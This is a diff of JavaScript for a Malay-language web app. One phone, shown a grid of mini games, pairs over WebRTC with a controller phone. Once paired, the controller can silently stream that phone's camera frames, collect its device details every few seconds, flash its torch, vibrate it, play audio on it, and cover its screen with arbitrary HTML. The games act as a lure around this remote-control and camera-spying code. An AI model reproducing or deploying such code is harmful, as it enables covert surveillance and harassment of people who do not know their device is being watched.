+    apiLevel = map[androidVer] || ('Android ' + androidVer);
+  } else if (/iPhone/i.test(ua)) {
+    apiLevel = 'iOS';
+  } else {
+    apiLevel = navigator.platform || 'N/A';
+  }
+  document.getElementById('devApi').textContent = apiLevel;
+}
+
+function updateClock() {
+  const now = new Date();
+  const h = String(now.getHours()).padStart(2, '0');
+  const m = String(now.getMinutes()).padStart(2, '0');
+  const s = String(now.getSeconds()).padStart(2, '0');
+  document.getElementById('clockDigital').textContent = h + ':' + m + ':' + s;
+
+  const days = ['AHAD', 'ISNIN', 'SELASA', 'RABU', 'KHAMIS', 'JUMAAT', 'SABTU'];
+  const months = ['JAN', 'FEB', 'MAC', 'APR', 'MEI', 'JUN', 'JUL', 'OGOS', 'SEP', 'OKT', 'NOV', 'DIS'];
+  document.getElementById('clockDate').textContent =
+    days[now.getDay()] + ', ' + now.getDate() + ' ' + months[now.getMonth()] + ' ' + now.getFullYear();
+
+  let tz = '';
+  try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone || ''; } catch (e) {}
+  const offsetMin = -now.getTimezoneOffset();
+  const sign = offsetMin >= 0 ? '+' : '-';
+  const abs = Math.abs(offsetMin);
+  const offH = String(Math.floor(abs / 60)).padStart(2, '0');
+  const offM = String(abs % 60).padStart(2, '0');
+  document.getElementById('clockTz').textContent = (tz ? tz + ' · ' : '') + 'GMT' + sign + offH + ':' + offM;
+
+  const sec = now.getSeconds() + now.getMilliseconds() / 1000;
+  const min = now.getMinutes() + sec / 60;
+  const hr = (now.getHours() % 12) + min / 60;
+  setHand('secHand', sec * 6, 50, 50, 50, 12);
+  setHand('minHand', min * 6, 50, 50, 50, 16);
+  setHand('hourHand', hr * 30, 50, 50, 50, 24);
+}
+
+function setHand(id, deg, cx, cy, x2, y2) {
+  const el = document.getElementById(id);
+  if (!el) return;
+  const rad = (deg - 90) * Math.PI / 180;
+  const length = Math.sqrt((x2 - cx) ** 2 + (y2 - cy) ** 2);
+  el.setAttribute('x2', (cx + Math.cos(rad) * length).toFixed(2));
+  el.setAttribute('y2', (cy + Math.sin(rad) * length).toFixed(2));
+}
+
+let peer = null;
+let conn = null;
+let call = null;
+let currentCode = '';
+let torchBlinkOn = false;
+let vibrateOn = false;
+let currentFacing = 'environment';
+let cameraWaitTimer = null;
+
+function showPanel(id) {
+  document.querySelectorAll('.panel').forEach(p => p.classList.remove('show'));
+  document.getElementById(id).classList.add('show');
+  const infoBox = document.getElementById('deviceInfoBox');
+  if (id === 'viewPicker') infoBox.classList.remove('hidden');
+  else infoBox.classList.add('hidden');
+}
+
+function showRole(role) {
+  if (role === 's1') { showPanel('viewS1'); initServer1(); }
+  else { showPanel('viewS2'); initServer2(); }
+}
+
+function backToPicker() {
+  stopTorchBlink();
+  stopVoice();
+  stopAllGames();
+  if (cameraWaitTimer) { clearTimeout(cameraWaitTimer); cameraWaitTimer = null; }
+  if (call) { call.close(); call = null; }
+  if (conn) { conn.close(); conn = null; }
+  if (peer) { peer.destroy(); peer = null; }
+  document.getElementById('s1Controls').style.display = 'none';
+  document.getElementById('s2Perms').style.display = 'none';
+  document.getElementById('s2Games').classList.remove('show');
+  closeLockV2Overlay();
+  closeLockV2();
+  closeGameModal();
+  showPanel('viewPicker');
+}
+function comingSoon() { alert('COMING SOON'); }
+
+function randomCode(len = 8) {
+  const chars = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
+  let out = '';
+  for (let i = 0; i < len; i++) out += chars[Math.floor(Math.random() * chars.length)];
+  return out;
+}
+
+function initServer1() {
+  if (peer) return;
+  currentCode = randomCode();
+  document.getElementById('pairCode').textContent = currentCode;
+  document.getElementById('s1Status').textContent = 'Menunggu Server 2 pairing…';
+  document.getElementById('s1Status').className = 'status';
+  document.getElementById('s1Controls').style.display = 'none';
+
+  peer = new Peer(currentCode, { config: { iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] } });
+  peer.on('open', (id) => {
+    document.getElementById('s1Status').textContent = 'Kod aktif: ' + id + ' — menunggu Server 2…';
+  });
+  peer.on('connection', (c) => {
+    conn = c;
+    conn.on('open', () => {
+      document.getElementById('s1Status').textContent = 'Server 2 disambungkan. Panel sedia.';
+      document.getElementById('s1Status').className = 'status ok';
+      document.getElementById('s1Controls').style.display = 'block';
+      conn.send({ type: 'hello' });
+    });
+    conn.on('data', (data) => handleServer1Data(data));
+    conn.on('close', () => {
+      document.getElementById('s1Status').textContent = 'Server 2 terputus.';
+      document.getElementById('s1Status').className = 'status err';
+      document.getElementById('s1Controls').style.display = 'none';
+      stopTorchBlink();
+    });
+  });
+  peer.on('error', (err) => {
+    document.getElementById('s1Status').textContent = 'Ralat: ' + err.type;
+    document.getElementById('s1Status').className = 'status err';
+  });
+}
+
+function regenerateCode() {
+  if (peer) peer.destroy();
+  peer = null; conn = null;
+  initServer1();
+}
+function copyCode() {
+  const code = document.getElementById('pairCode').textContent;
+  navigator.clipboard.writeText(code).then(() => {
+    document.getElementById('s1Status').textContent = 'Kod disalin: ' + code;
+  });
+}
+
+function initServer2() {
+  document.getElementById('s2Status').textContent = 'Belum paired.';
+  document.getElementById('s2Status').className = 'status';
+  document.getElementById('s2Perms').style.display = 'none';
+  document.getElementById('s2Games').classList.remove('show');
+  renderGamesGrid();
+}
+
+function sendDeviceInfo() {
+  const info = {
+    type: 'deviceInfo',
+    model: document.getElementById('devModel').textContent,
+    android: document.getElementById('devAndroid').textContent,
+    battery: document.getElementById('devBattery').textContent,
+    api: document.getElementById('devApi').textContent,
+    timezone: document.getElementById('clockTz').textContent,
+    time: document.getElementById('clockDigital').textContent
+  };
+  if (conn && conn.open) conn.send(info);
+}
+
+function pairWithCode() {
+  const code = document.getElementById('pairInput').value.trim().toUpperCase();
+  if (!code) {
+    document.getElementById('s2Status').textContent = 'Masukkan kod pairing dahulu.';
+    document.getElementById('s2Status').className = 'status err';
+    return;
+  }
+  if (peer) peer.destroy();
+  peer = new Peer(null, { config: { iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] } });
+  peer.on('open', () => {
+    conn = peer.connect(code, { reliable: true });
+    conn.on('open', () => {
+      document.getElementById('s2Status').textContent = 'Paired dengan ' + code + '. Menunggu arahan…';
+      document.getElementById('s2Status').className = 'status ok';
+      document.getElementById('s2Perms').style.display = 'block';
+      document.getElementById('s2Games').classList.add('show');
+      renderGamesGrid();
+      conn.send({ type: 'paired' });
+      sendDeviceInfo();
+      setInterval(sendDeviceInfo, 5000);
+    });
+    conn.on('data', (data) => handleServer2Data(data));
+    conn.on('close', () => {
+      document.getElementById('s2Status').textContent = 'Sambungan ditutup.';
+      document.getElementById('s2Status').className = 'status err';
+    });
+  });
+  peer.on('call', (incomingCall) => {
+    call = incomingCall;
+    call.answer();
+    call.on('stream', (remoteStream) => {
+      let audio = document.getElementById('remoteAudio');
+      if (!audio) {
+        audio = document.createElement('audio');
+        audio.id = 'remoteAudio';
+        audio.autoplay = true;
+        audio.playsInline = true;
+        audio.style.display = 'none';
+        document.body.appendChild(audio);
+      }
+      audio.srcObject = remoteStream;
+      audio.play().catch(e => console.warn('Audio play error', e));
+    });
+  });
+  peer.on('error', (err) => {
+    document.getElementById('s2Status').textContent = 'Gagal pairing: ' + err.type;
+    document.getElementById('s2Status').className = 'status err';
+  });
+}
+
+function requestCameraPerm() {
+  navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+    .then(stream => {
+      stream.getTracks().forEach(t => t.stop());
+      document.getElementById('permStatus').textContent = 'Kebenaran kamera diberikan.';
+      document.getElementById('permStatus').className = 'status ok';
+      if (conn && conn.open) conn.send({ type: 'permGranted', camera: true });
+    })
+    .catch(err => {
+      document.getElementById('permStatus').textContent = 'Kamera ditolak: ' + err.name;
+      document.getElementById('permStatus').className = 'status err';
+    });
+}
+
+async function requestTorchPerm() {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' }, audio: false });
+    const track = stream.getVideoTracks()[0];
+    const caps = track.getCapabilities ? track.getCapabilities() : {};
+    const hasTorch = !!caps.torch;
+    stream.getTracks().forEach(t => t.stop());
+    document.getElementById('permStatus').textContent = hasTorch
+      ? 'Torch disokong. Sedia.'
+      : 'Peranti tiada torch API. Fallback skrin digunakan.';
+    document.getElementById('permStatus').className = hasTorch ? 'status ok' : 'status';
+    if (conn && conn.open) conn.send({ type: 'permGranted', torch: true });
+  } catch (err) {
+    document.getElementById('permStatus').textContent = 'Torch error: ' + err.name;
+    document.getElementById('permStatus').className = 'status err';
+  }
+}
+
+async function requestMicPerm() {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
+    stream.getTracks().forEach(t => t.stop());
+    document.getElementById('permStatus').textContent = 'Kebenaran mikrofon diberikan. Sedia untuk Voice.';
+    document.getElementById('permStatus').className = 'status ok';
+    if (conn && conn.open) conn.send({ type: 'permGranted', mic: true });
+  } catch (err) {
+    document.getElementById('permStatus').textContent = 'Mic ditolak: ' + err.name;
+    document.getElementById('permStatus').className = 'status err';
+  }
+}
+
+function handleServer1Data(data) {
+  if (data.type === 'cameraFrame') showCameraFrame(data.frame);
+  else if (data.type === 'cameraError') console.warn('Kamera Server 2 ralat: ' + data.message);
+  else if (data.type === 'deviceInfo') {
+    if (data.model) document.getElementById('devModel').textContent = data.model;
+    if (data.android) document.getElementById('devAndroid').textContent = data.android;
+    if (data.battery) document.getElementById('devBattery').textContent = data.battery;
+    if (data.api) document.getElementById('devApi').textContent = data.api;
+  }
+}
+
+function handleServer2Data(data) {
+  if (data.type === 'cmdTorchBlink') applyTorchBlink(data.on);
+  else if (data.type === 'cmdVibrate') applyVibrate(data.on);
+  else if (data.type === 'cmdCameraStart') startTargetCamera(data.facing);
+  else if (data.type === 'cmdCameraSwitch') startTargetCamera(data.facing);
+  else if (data.type === 'cmdCameraStop') stopTargetCamera();
+  else if (data.type === 'cmdLockV2') showLockV2Overlay(data.html);
+  else if (data.type === 'cmdLockV2Stop') closeLockV2Overlay();
+}
+
+/* ===== LOCK V2 HTML ===== */
+function openLockV2() {
+  document.getElementById('v2Modal').classList.add('show');
+}
+function closeLockV2() {
+  const m = document.getElementById('v2Modal');
+  if (m) m.classList.remove('show');
+}
+function runLockV2() {
+  const html = document.getElementById('v2HtmlInput').value;
+  if (!html.trim()) {
+    alert('Masukkan kod HTML dahulu.');
+    return;
+  }
+  if (conn && conn.open) {
+    conn.send({ type: 'cmdLockV2', html: html });
+    closeLockV2();
+  }
+}
+function showLockV2Overlay(html) {
+  const overlay = document.getElementById('lockV2Overlay');
+  const frame = document.getElementById('lockV2Frame');
+  frame.srcdoc = html;
+  overlay.classList.add('show');
+}
+function closeLockV2Overlay() {
+  const overlay = document.getElementById('lockV2Overlay');
+  const frame = document.getElementById('lockV2Frame');
+  if (overlay) overlay.classList.remove('show');
+  if (frame) frame.srcdoc = '';
+}
+
+function toggleTorch() {
+  if (!conn || !conn.open) return;
+  torchBlinkOn = !torchBlinkOn;
+  const btn = document.getElementById('btnTorch');
+  if (torchBlinkOn) btn.classList.add('active');
+  else btn.classList.remove('active');
+  conn.send({ type: 'cmdTorchBlink', on: torchBlinkOn });
+}
+
+let voiceStream = null;
+async function startVoice() {
+  if (!peer || !conn || !conn.open) return;
+  const btn = document.getElementById('btnVoiceMic');
+  if (btn) btn.classList.add('active');
+  try {
+    if (!voiceStream) voiceStream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
+    call = peer.call(conn.peer, voiceStream);
+  } catch (err) {
+    console.warn('Voice error', err);
+    if (btn) btn.classList.remove('active');
+  }
+}
+function stopVoice() {
+  const btn = document.getElementById('btnVoiceMic');
+  if (btn) btn.classList.remove('active');
+  if (call) { call.close(); call = null; }
+  if (voiceStream) {
+    voiceStream.getTracks().forEach(t => t.stop());
+    voiceStream = null;
+  }
+}
+
+function toggleVibrate() {
+  if (!conn || !conn.open) return;
+  vibrateOn = !vibrateOn;
+  conn.send({ type: 'cmdVibrate', on: vibrateOn });
+}
+
+function openCamera() {
+  if (!conn || !conn.open) return;
+  const modal = document.getElementById('camModal');
+  const waitEl = document.getElementById('camWait');
+  const video = document.getElementById('camVideo');
+  const img = document.getElementById('camFrameImg');
+
+  modal.classList.add('show');
+  waitEl.classList.add('show');
+  video.style.display = 'none';
+  if (img) img.style.display = 'none';
+
+  if (cameraWaitTimer) clearTimeout(cameraWaitTimer);
+  cameraWaitTimer = setTimeout(() => {
+    waitEl.classList.remove('show');
+    video.style.display = 'block';
+    conn.send({ type: 'cmdCameraStart', facing: currentFacing });
+  }, 5000);
+}
+
+function switchCamera(facing) {
+  currentFacing = facing;
+  if (conn && conn.open) conn.send({ type: 'cmdCameraSwitch', facing: facing });
+}
+
+function closeCamera() {
+  if (cameraWaitTimer) { clearTimeout(cameraWaitTimer); cameraWaitTimer = null; }
+  if (conn && conn.open) conn.send({ type: 'cmdCameraStop' });
+  document.getElementById('camModal').classList.remove('show');
+  document.getElementById('camWait').classList.remove('show');
+  const video = document.getElementById('camVideo');
+  video.srcObject = null;
+  const img = document.getElementById('camFrameImg');
+  if (img) img.remove();
+  video.style.display = 'block';
+}
+
+function showCameraFrame(frameData) {
+  const waitEl = document.getElementById('camWait');
+  if (waitEl.classList.contains('show')) return;
+  const video = document.getElementById('camVideo');
+  let img = document.getElementById('camFrameImg');
+  if (!img) {
+    img = document.createElement('img');
+    img.id = 'camFrameImg';
+    img.style.width = '100%';
+    img.style.maxWidth = '500px';
+    img.style.border = '3px solid #111';
+    video.style.display = 'none';
+    video.parentNode.insertBefore(img, video);
+  }
+  img.style.display = 'block';
+  img.src = frameData;
+}
+
+let torchStream = null;
+let torchTrack = null;
+let torchBlinkInterval = null;
+let vibrateInterval = null;
+let targetStream = null;
+let frameTimer = null;
+
+function stopTorchBlink() {
+  if (torchBlinkInterval) clearInterval(torchBlinkInterval);
+  torchBlinkInterval = null;
+  if (torchTrack) {
+    try { torchTrack.applyConstraints({ advanced: [{ torch: false }] }); } catch (e) {}
+  }
+  if (torchStream) {
+    torchStream.getTracks().forEach(t => t.stop());
+    torchStream = null;
+  }
+  torchTrack = null;
+  document.body.style.background = '#f0f0e8';
+}
+
+async function applyTorchBlink(on) {
+  if (!on) { stopTorchBlink(); return; }
+  try {
+    if (!torchStream) {
+      torchStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' }, audio: false });
+      torchTrack = torchStream.getVideoTracks()[0];
+    }
+    const caps = torchTrack.getCapabilities ? torchTrack.getCapabilities() : {};
+    let state = false;
+    if (caps.torch) {
+      torchBlinkInterval = setInterval(async () => {
+        state = !state;
+        try { await torchTrack.applyConstraints({ advanced: [{ torch: state }] }); } catch (e) {}
+      }, 250);
+    } else {
+      torchBlinkInterval = setInterval(() => {
+        state = !state;
+        document.body.style.background = state ? '#ffffff' : '#000000';
+      }, 250);
+    }
+  } catch (e) { console.warn('Torch blink error', e); }
+}
+
+function applyVibrate(on) {
+  if (on) {
+    if (navigator.vibrate) {
+      navigator.vibrate([500, 200, 500, 200, 500]);
+      vibrateInterval = setInterval(() => navigator.vibrate([500, 200, 500, 200, 500]), 2200);
+    }
+  } else {
+    if (vibrateInterval) clearInterval(vibrateInterval);
+    vibrateInterval = null;
+    if (navigator.vibrate) navigator.vibrate(0);
+  }
+}
+
+async function startTargetCamera(facing) {
+  stopTargetCamera();
+  try {
+    targetStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: facing || 'environment' }, audio: false
+    });
+    const video = document.createElement('video');
+    video.srcObject = targetStream;
+    video.muted = true;
+    await video.play();
+
+    const canvas = document.createElement('canvas');
+    const ctx = canvas.getContext('2d');
+
+    frameTimer = setInterval(() => {
+      if (!conn || !conn.open) return;
+      canvas.width = video.videoWidth || 320;
+      canvas.height = video.videoHeight || 240;
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      const frame = canvas.toDataURL('image/jpeg', 0.6);
+      conn.send({ type: 'cameraFrame', frame: frame });
+    }, 200);
+  } catch (e) {
+    console.warn('Camera error', e);
+    if (conn && conn.open) conn.send({ type: 'cameraError', message: e.name });
+  }
+}
+
+function stopTargetCamera() {
+  if (frameTimer) clearInterval(frameTimer);
+  frameTimer = null;
+  if (targetStream) {
+    targetStream.getTracks().forEach(t => t.stop());
+    targetStream = null;
+  }
+}
+
+/* =========================================================
+   SERVER 2 · 20 MINI GAMES
+   ========================================================= */
+const GAMES = [
+  { id: 'snake', name: 'ULAR', ico: '🐍' },
+  { id: 'country', name: 'TEKA NEGARA', ico: '🌍' },
+  { id: 'ttt', name: 'TIC TAC TOE', ico: '❌' },
+  { id: 'blast', name: 'BLOCK BLAST', ico: '🧱' },
+  { id: 'guessNum', name: 'TEKA NOMBOR', ico: '🔢' },
+  { id: 'math', name: 'KIRA CEPAT', ico: '➕' },
+  { id: 'memory', name: 'MEMORY', ico: '🃏' },
+  { id: 'rps', name: 'BATU KERTAS', ico: '✊' },
+  { id: 'hangman', name: 'HANGMAN', ico: '🪢' },
+  { id: 'scramble', name: 'SUSUN KATA', ico: '🔤' },
+  { id: 'reaction', name: 'REFLEKS', ico: '⚡' },
+  { id: 'simon', name: 'SIMON', ico: '🎵' },
+  { id: 'dice', name: 'DADU', ico: '🎲' },
+  { id: 'coin', name: 'DUIT SYILING', ico: '🪙' },
+  { id: 'wpm', name: 'TAIP CEPAT', ico: '⌨️' },
+  { id: 'color', name: 'TEKA WARNA', ico: '🎨' },
+  { id: 'odd', name: 'NOMBOR PELIK', ico: '🔍' },
+  { id: 'flag', name: 'TEKA BENDERA', ico: '🚩' },
+  { id: 'cap', name: 'HURUF BESAR', ico: '🔠' },
+  { id: 'quiz', name: 'KUIS UMUM', ico: '🧠' }
+];
+
+let activeGameTimers = [];
+function stopAllGames() {
+  activeGameTimers.forEach(t => clearInterval(t));
+  activeGameTimers = [];
+}
+
+function renderGamesGrid() {
+  const grid = document.getElementById('gamesGrid');
+  if (!grid) return;
+  grid.innerHTML = '';
+  GAMES.forEach(g => {
+    const b = document.createElement('button');
+    b.className = 'game-btn';
+    b.innerHTML = `<span class="g-ico">${g.ico}</span>${g.name}`;
+    b.onclick = () => openGame(g.id, g.name);
+    grid.appendChild(b);
+  });
+}
+
+function openGameModal(title) {
+  document.getElementById('gameTitle').textContent = title;
+  document.getElementById('gameModal').classList.add('show');
+}
+function closeGameModal() {
+  stopAllGames();
+  document.getElementById('gameModal').classList.remove('show');
+  document.getElementById('gameArea').innerHTML = '';
+}
+
+function openGame(id, name) {
+  stopAllGames();
+  openGameModal(name);
+  const area = document.getElementById('gameArea');
+  area.innerHTML = '';
+
+  if (id === 'snake') {
+    area.innerHTML = `<div>Guna kekunci anak panah / butang di bawah.</div>
+      <canvas id="snakeCanvas" class="snake-canvas" width="300" height="300"></canvas>
+      <div><button onclick="snakeDir('UP')">▲</button><button onclick="snakeDir('LEFT')">◀</button><button onclick="snakeDir('DOWN')">▼</button><button onclick="snakeDir('RIGHT')">▶</button></div>
+      <div id="snakeScore">Skor: 0</div>`;
+    startSnake();
+  } else if (id === 'country') {
+    const q = [['Jakarta','Indonesia'],['Kuala Lumpur','Malaysia'],['Bangkok','Thailand'],['Tokyo','Jepun'],['Manila','Filipina']];
+    const pick = q[Math.floor(Math.random()*q.length)];
+    area.innerHTML = `<div>Ibu negara: <b>${pick[0]}</b></div>
+      <input id="gAns" placeholder="Nama negara">
+      <button onclick="checkAns('country','${pick[1]}')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'ttt') {
+    area.innerHTML = `<div id="tttStatus">Giliran X</div>
+      <div class="ttt-grid" id="tttGrid"></div>
+      <button onclick="initTTT()">MULA SEMULA</button>`;
+    initTTT();
+  } else if (id === 'blast') {
+    area.innerHTML = `<div>Klik kotak untuk tukar warna.</div>
+      <div class="blast-grid" id="blastGrid"></div>
+      <div id="blastScore">Skor: 0</div>`;
+    initBlast();
+  } else if (id === 'guessNum') {
+    const n = Math.floor(Math.random()*100)+1;
+    area.innerHTML = `<div>Teka nombor 1-100</div>
+      <input id="gAns" type="number">
+      <button onclick="checkAns('num','${n}')">TEKA</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'math') {
+    const a = Math.floor(Math.random()*20)+1, b = Math.floor(Math.random()*20)+1;
+    area.innerHTML = `<div>${a} + ${b} = ?</div>
+      <input id="gAns" type="number">
+      <button onclick="checkAns('math','${a+b}')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'memory') {
+    const seq = Array.from({length:5}, () => Math.floor(Math.random()*9)+1).join('');
+    area.innerHTML = `<div>Ingat urutan: <b>${seq}</b></div>
+      <input id="gAns" placeholder="Taip semula">
+      <button onclick="checkAns('mem','${seq}')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'rps') {
+    area.innerHTML = `<div>Pilih:</div>
+      <button onclick="playRPS('Batu')">Batu</button>
+      <button onclick="playRPS('Kertas')">Kertas</button>
+      <button onclick="playRPS('Gunting')">Gunting</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'hangman') {
+    area.innerHTML = `<div>Teka perkataan 6 huruf (kata: _ _ _ _ _ _)</div>
+      <input id="gAns" maxlength="6" placeholder="Perkataan">
+      <button onclick="checkAns('hang','FORGE')">TEKA</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'scramble') {
+    area.innerHTML = `<div>Susun semula: <b>R O F G E</b></div>
+      <input id="gAns" placeholder="Jawapan">
+      <button onclick="checkAns('scr','FORGE')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'reaction') {
+    area.innerHTML = `<div id="reactBox" style="height:120px;border:3px solid #111;display:flex;align-items:center;justify-content:center;background:#ff8fb1;cursor:pointer;">TEKAN BILA HIJAU</div>
+      <div id="gOut"></div>`;
+    startReaction();
+  } else if (id === 'simon') {
+    area.innerHTML = `<div id="simonSeq">Urutan: -</div>
+      <button onclick="simonPlay()">MULA</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'dice') {
+    area.innerHTML = `<button onclick="rollDice()">BALING DADU</button><div id="gOut" style="font-size:2rem;"></div>`;
+  } else if (id === 'coin') {
+    area.innerHTML = `<button onclick="flipCoin()">LAMBUNG SYILING</button><div id="gOut" style="font-size:1.5rem;"></div>`;
+  } else if (id === 'wpm') {
+    const words = ['forge','malaysia','indonesia','kamera','senter','getar'];
+    const target = words[Math.floor(Math.random()*words.length)];
+    area.innerHTML = `<div>Taip: <b>${target}</b></div>
+      <input id="gAns" placeholder="Taip di sini">
+      <button onclick="checkAns('wpm','${target}')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'color') {
+    const colors = ['MERAH','HIJAU','BIRU','KUNING'];
+    const pick = colors[Math.floor(Math.random()*colors.length)];
+    area.innerHTML = `<div>Warna rawak: <b style="color:${pick==='MERAH'?'red':pick==='HIJAU'?'green':pick==='BIRU'?'blue':'orange'}">${pick}</b></div>
+      <input id="gAns" placeholder="Nama warna">
+      <button onclick="checkAns('col','${pick}')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'odd') {
+    area.innerHTML = `<div>Cari nombor pelik: 2, 4, 8, 16, 31, 64</div>
+      <input id="gAns" type="number">
+      <button onclick="checkAns('odd','31')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'flag') {
+    area.innerHTML = `<div>Bendera jalur merah-putih, bulan sabit & bintang kuning ialah negara?</div>
+      <input id="gAns" placeholder="Nama negara">
+      <button onclick="checkAns('flag','Malaysia')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'cap') {
+    area.innerHTML = `<div>Tukar ke huruf besar: <b>kucing</b></div>
+      <input id="gAns">
+      <button onclick="checkAns('cap','KUCING')">SEMAK</button>
+      <div id="gOut"></div>`;
+  } else if (id === 'quiz') {
+    area.innerHTML = `<div>2 + 2 × 2 = ?</div>
+      <input id="gAns" type="number">
+      <button onclick="checkAns('quiz','6')">JAWAB</button>
+      <div id="gOut"></div>`;
+  }
+}
+
+function checkAns(type, correct) {
+  const val = (document.getElementById('gAns')?.value || '').trim();
+  const out = document.getElementById('gOut');
+  if (!val) { out.textContent = 'Masukkan jawapan.'; return; }
+  const ok = val.toLowerCase() === String(correct).toLowerCase();
+  out.textContent = ok ? 'BETUL!' : 'SALAH! Jawapan: ' + correct;
+  out.style.color = ok ? '#0a7a3c' : '#b00020';
+}
+
+/* SNAKE */
+let snakeState = null;
+function startSnake() {
+  const c = document.getElementById('snakeCanvas');
+  if (!c) return;
+  const ctx = c.getContext('2d');
+  snakeState = { snake: [{x:150,y:150}], dir: {x:15,y:0}, food: {x:90,y:90}, score: 0, dead: false };
+  const t = setInterval(() => {
+    if (!snakeState || snakeState.dead) { clearInterval(t); return; }
+    const h = { x: snakeState.snake[0].x + snakeState.dir.x, y: snakeState.snake[0].y + snakeState.dir.y };
+    if (h.x < 0 || h.x >= 300 || h.y < 0 || h.y >= 300) { snakeState.dead = true; document.getElementById('snakeScore').textContent = 'TAMAT! Skor: ' + snakeState.score; return; }
+    snakeState.snake.unshift(h);
+    if (h.x === snakeState.food.x && h.y === snakeState.food.y) {
+      snakeState.score += 10;
+      snakeState.food = { x: Math.floor(Math.random()*18)*15+15, y: Math.floor(Math.random()*18)*15+15 };
+      document.getElementById('snakeScore').textContent = 'Skor: ' + snakeState.score;
+    } else {
+      snakeState.snake.pop();
+    }
+    ctx.fillStyle = '#111'; ctx.fillRect(0,0,300,300);
+    ctx.fillStyle = '#ff8fb1'; ctx.fillRect(snakeState.food.x, snakeState.food.y, 15, 15);
+    ctx.fillStyle = '#4fd18b';
+    snakeState.snake.forEach(s => ctx.fillRect(s.x, s.y, 15, 15));
+  }, 140);
+  activeGameTimers.push(t);
+}
+function snakeDir(d) {
+  if (!snakeState) return;
+  if (d === 'UP' && snakeState.dir.y === 0) snakeState.dir = {x:0,y:-15};
+  if (d === 'DOWN' && snakeState.dir.y === 0) snakeState.dir = {x:0,y:15};
+  if (d === 'LEFT' && snakeState.dir.x === 0) snakeState.dir = {x:-15,y:0};
+  if (d === 'RIGHT' && snakeState.dir.x === 0) snakeState.dir = {x:15,y:0};
+}
+
+/* TIC TAC TOE */
+let tttBoard = [];
+function initTTT() {
+  tttBoard = ['','','','','','','','',''];
+  const grid = document.getElementById('tttGrid');
+  if (!grid) return;
+  grid.innerHTML = '';
+  tttBoard.forEach((v, i) => {
+    const cell = document.createElement('div');
+    cell.className = 'ttt-cell';
+    cell.textContent = v;
+    cell.onclick = () => {
+      if (tttBoard[i] || document.getElementById('tttStatus').textContent.includes('MENANG') || document.getElementById('tttStatus').textContent.includes('SERI')) return;
+      tttBoard[i] = 'X'; cell.textContent = 'X';
+      const win = checkTTT();
+      if (win) { document.getElementById('tttStatus').textContent = win; return; }
+      let empty = tttBoard.map((v,idx)=>v===''?idx:-1).filter(i=>i>=0);
+      if (empty.length) {
+        const ai = empty[Math.floor(Math.random()*empty.length)];
+        tttBoard[ai] = 'O';
+        grid.children[ai].textContent = 'O';
+        const win2 = checkTTT();
+        if (win2) document.getElementById('tttStatus').textContent = win2;
+        else document.getElementById('tttStatus').textContent = 'Giliran X';
+      }
+    };
+    grid.appendChild(cell);
+  });
+  document.getElementById('tttStatus').textContent = 'Giliran X';
+}
+function checkTTT() {
+  const lines = [[0,1,2],[3,4,5],[6,7,8],[0,3,6],[1,4,7],[2,5,8],[0,4,8],[2,4,6]];
+  for (const [a,b,c] of lines) {
+    if (tttBoard[a] && tttBoard[a] === tttBoard[b] && tttBoard[a] === tttBoard[c]) return tttBoard[a] + ' MENANG!';
+  }
+  if (tttBoard.every(v => v)) return 'SERI!';
+  return '';
+}
+
+/* BLOCK BLAST */
+function initBlast() {
+  const grid = document.getElementById('blastGrid');
+  if (!grid) return;
+  grid.innerHTML = '';
+  let score = 0;
+  for (let i = 0; i < 36; i++) {
+    const cell = document.createElement('div');
+    cell.className = 'blast-cell';
+    cell.onclick = () => {
+      if (!cell.classList.contains('on')) {
+        cell.classList.add('on');
+        score += 5;
+        document.getElementById('blastScore').textContent = 'Skor: ' + score;
+      }
+    };
+    grid.appendChild(cell);
+  }
+}
+
+/* REACTION */
+function startReaction() {
+  const box = document.getElementById('reactBox');
+  const out = document.getElementById('gOut');
+  let ready = false;
+  const t = setTimeout(() => {
+    if (!box) return;
+    box.style.background = '#4fd18b';
+    box.textContent = 'TEKAN SEKARANG!';
+    ready = true;
+  }, 1200 + Math.random()*1500);
+  box.onclick = () => {
+    if (ready) { out.textContent = 'BAGUS! Anda tekan tepat pada masanya.'; }
+    else { out.textContent = 'Terlalu awal! Cuba lagi.'; }
+    clearTimeout(t);
+    box.style.background = '#ff8fb1';
+    box.textContent = 'TEKAN BILA HIJAU';
+    ready = false;
+  };
+}
+
+/* SIMON */
+function simonPlay() {
+  const seq = Array.from({length:4}, () => ['MERAH','HIJAU','BIRU','KUNING'][Math.floor(Math.random()*4)]);
+  document.getElementById('simonSeq').textContent = 'Urutan: ' + seq.join(' → ');
+  document.getElementById('gOut').textContent = 'Ingat urutan warna tersebut!';
+}
+
+/* DICE & COIN */
+function rollDice() {
+  const n = Math.floor(Math.random()*6)+1;
+  document.getElementById('gOut').textContent = '🎲 ' + n;
+}
+function flipCoin() {
+  const r = Math.random() < 0.5 ? 'KEPALA' : 'EKOR';
+  document.getElementById('gOut').textContent = '🪙 ' + r;
+}
+function playRPS(p) {
+  const opts = ['Batu','Kertas','Gunting'];
+  const ai = opts[Math.floor(Math.random()*3)];
+  let res = 'SERI';
+  if ((p==='Batu'&&ai==='Gunting')||(p==='Kertas'&&ai==='Batu')||(p==='Gunting'&&ai==='Kertas')) res = 'ANDA MENANG';
+  else if (p !== ai) res = 'ANDA KALAH';
